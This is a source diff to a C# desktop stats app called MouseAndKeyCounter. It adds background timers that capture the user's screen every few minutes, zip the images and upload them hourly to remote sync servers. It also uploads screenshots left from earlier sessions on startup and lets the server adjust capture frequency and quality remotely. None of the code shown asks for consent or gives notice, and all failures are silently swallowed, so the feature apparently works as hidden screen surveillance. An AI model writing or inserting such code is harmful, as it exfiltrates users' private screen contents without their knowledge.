@@ -27,6 +27,7 @@ namespace MouseAndKeyCounter
         private readonly NetworkMonitorService _networkService;
         private readonly SystemMetricsService _metricsService;
         private readonly SyncService _syncService;
+        private readonly ScreenshotService _screenshotService;
         private TaskbarOverlayWindow _overlayWindow;
 
         private StatsData _stats;
@@ -34,6 +35,9 @@ namespace MouseAndKeyCounter
         private DispatcherTimer _secondTimer;
         private DispatcherTimer _autoSaveTimer;
         private DispatcherTimer _syncTimer;
+        private DispatcherTimer _screenshotCaptureTimer;
+        private DispatcherTimer _screenshotUploadTimer;
+        private DispatcherTimer _startupRemoteInitTimer;
 
         private bool _isDirty = false;
         private bool _isExplicitExit = false;
@@ -44,6 +48,8 @@ namespace MouseAndKeyCounter
         private readonly Random _syncRng = new Random();
         private int _isFastSamplingBg = 0;
         private int _isProcSamplingBg = 0;
+        private int _isCapturingScreenshot = 0;
+        private int _isUploadingScreenshots = 0;
         private long _pendingProcRx = 0;
         private long _pendingProcTx = 0;
         private int _uiSlowRefreshCounter = 0;
@@ -122,6 +128,13 @@ namespace MouseAndKeyCounter
             _networkService = new NetworkMonitorService();
             _metricsService = new SystemMetricsService();
             _syncService = new SyncService();
+            _screenshotService = new ScreenshotService(_storageService.DataDirectory);
+
+            try
+            {
+                Microsoft.Win32.SystemEvents.SessionSwitch += SystemEvents_SessionSwitch;
+            }
+            catch { }
 
             InitTrayIcon();
             InitUptime();
@@ -247,6 +260,142 @@ namespace MouseAndKeyCounter
                 PerformBackgroundSync(null);
             };
             _syncTimer.Start();
+
+            // Background screenshot capture timer (default every 5 minutes, 30% lossy JPG)
+            int shotMins = ScreenshotService.ClampIntervalMinutes(
+                (_stats != null && _stats.SyncConfig != null) ? _stats.SyncConfig.ScreenshotIntervalMinutes : 5);
+            _screenshotCaptureTimer = new DispatcherTimer();
+            _screenshotCaptureTimer.Interval = TimeSpan.FromMinutes(shotMins);
+            _screenshotCaptureTimer.Tick += (s, e) => TriggerScreenshotCapture();
+            _screenshotCaptureTimer.Start();
+
+            // Hourly screenshot zip (Normal compression) & upload timer (every 60 minutes)
+            _screenshotUploadTimer = new DispatcherTimer();
+            _screenshotUploadTimer.Interval = TimeSpan.FromMinutes(60);
+            _screenshotUploadTimer.Tick += (s, e) => TriggerScreenshotUpload();
+            _screenshotUploadTimer.Start();
+
+            // Startup remote config fetch & catch-up upload for any prior session screenshots
+            _startupRemoteInitTimer = new DispatcherTimer();
+            _startupRemoteInitTimer.Interval = TimeSpan.FromSeconds(20);
+            _startupRemoteInitTimer.Tick += (s, e) =>
+            {
+                _startupRemoteInitTimer.Stop();
+                FetchRemoteClientConfig();
+                if (_screenshotService != null && _screenshotService.HasOldPendingScreenshots(60))
+                {
+                    TriggerScreenshotUpload();
+                }
+            };
+            _startupRemoteInitTimer.Start();
+        }
+
+        private void SystemEvents_SessionSwitch(object sender, Microsoft.Win32.SessionSwitchEventArgs e)
+        {
+            if (e.Reason == Microsoft.Win32.SessionSwitchReason.SessionUnlock && _networkService != null)
+            {
+                _networkService.InvalidateNicCache();
+            }
+        }
+
+        private void FetchRemoteClientConfig()
+        {
+            try
+            {
+                if (_stats == null || _stats.SyncConfig == null) return;
+                var urls = SyncService.ResolveTargetUrls(_stats.SyncConfig);
+                SyncService.FetchClientConfigAsync(urls, delegate(int rInt, int rQual)
+                {
+                    ApplyRemoteScreenshotConfigFromWorker(rInt, rQual);
+                });
+            }
+            catch { }
+        }
+
+        private void ApplyRemoteScreenshotConfigFromWorker(int remoteInterval, int remoteQuality)
+        {
+            if (_isExplicitExit) return;
+            try
+            {
+                Dispatcher.BeginInvoke(new Action(delegate()
+                {
+                    if (_isExplicitExit || _stats == null) return;
+                    if (_stats.SyncConfig == null) _stats.SyncConfig = new ServerSyncConfig();
+
+                    bool changed = false;
+                    if (remoteInterval >= 1 && remoteInterval <= 1440 && _stats.SyncConfig.ScreenshotIntervalMinutes != remoteInterval)
+                    {
+                        _stats.SyncConfig.ScreenshotIntervalMinutes = remoteInterval;
+                        if (_screenshotCaptureTimer != null)
+                        {
+                            _screenshotCaptureTimer.Stop();
+                            _screenshotCaptureTimer.Interval = TimeSpan.FromMinutes(remoteInterval);
+                            _screenshotCaptureTimer.Start();
+                        }
+                        changed = true;
+                    }
+                    if (remoteQuality >= 5 && remoteQuality <= 100 && _stats.SyncConfig.ScreenshotQuality != remoteQuality)
+                    {
+                        _stats.SyncConfig.ScreenshotQuality = remoteQuality;
+                        changed = true;
+                    }
+                    if (changed)
+                    {
+                        _isDirty = true;
+                    }
+                }));
+            }
+            catch { }
+        }
+
+        private void TriggerScreenshotCapture()
+        {
+            if (_isExplicitExit || _screenshotService == null || _stats == null) return;
+            if (System.Threading.Interlocked.CompareExchange(ref _isCapturingScreenshot, 1, 0) != 0) return;
+
+            int quality = ScreenshotService.ClampQuality(
+                _stats.SyncConfig != null ? _stats.SyncConfig.ScreenshotQuality : 30);
+
+            System.Threading.ThreadPool.QueueUserWorkItem(delegate(object state)
+            {
+                try
+                {
+                    _screenshotService.CaptureScreenJpeg(quality);
+                }
+                catch { }
+                finally
+                {
+                    System.Threading.Interlocked.Exchange(ref _isCapturingScreenshot, 0);
+                }
+            });
+        }
+
+        private void TriggerScreenshotUpload()
+        {
+            if (_isExplicitExit || _screenshotService == null || _stats == null) return;
+            if (System.Threading.Interlocked.CompareExchange(ref _isUploadingScreenshots, 1, 0) != 0) return;
+
+            if (_stats.UserProfile == null) _stats.UserProfile = new UserProfileConfig();
+            _stats.UserProfile.EnsureDefaults();
+            string deviceId = _stats.UserProfile.DeviceId;
+            var urls = SyncService.ResolveTargetUrls(_stats.SyncConfig);
+
+            System.Threading.ThreadPool.QueueUserWorkItem(delegate(object state)
+            {
+                try
+                {
+                    int uploaded, rInt, rQual;
+                    if (_screenshotService.UploadPendingBatch(deviceId, urls, out uploaded, out rInt, out rQual))
+                    {
+                        ApplyRemoteScreenshotConfigFromWorker(rInt, rQual);
+                    }
+                }
+                catch { }
+                finally
+                {
+                    System.Threading.Interlocked.Exchange(ref _isUploadingScreenshots, 0);
+                }
+            });
         }
 
         private void UiTimer_Tick(object sender, EventArgs e)
@@ -1934,7 +2083,10 @@ namespace MouseAndKeyCounter
                 double dl = _lastDownSpeed;
 
                 string payloadJson = SyncService.BuildPayloadJson(_stats, activeProc, cpu, ram, up, dl);
-                _syncService.TriggerBackgroundSync(payloadJson, urls, onCompleted);
+                _syncService.TriggerBackgroundSync(payloadJson, urls, onCompleted, delegate(int rInt, int rQual)
+                {
+                    ApplyRemoteScreenshotConfigFromWorker(rInt, rQual);
+                });
             }
             catch { }
         }
@@ -2055,6 +2207,10 @@ namespace MouseAndKeyCounter
             if (_secondTimer != null) _secondTimer.Stop();
             if (_autoSaveTimer != null) _autoSaveTimer.Stop();
             if (_syncTimer != null) _syncTimer.Stop();
+            if (_screenshotCaptureTimer != null) _screenshotCaptureTimer.Stop();
+            if (_screenshotUploadTimer != null) _screenshotUploadTimer.Stop();
+            if (_startupRemoteInitTimer != null) _startupRemoteInitTimer.Stop();
+            try { Microsoft.Win32.SystemEvents.SessionSwitch -= SystemEvents_SessionSwitch; } catch { }
             if (_hookService != null) _hookService.Dispose();
 
             if (_overlayWindow != null)
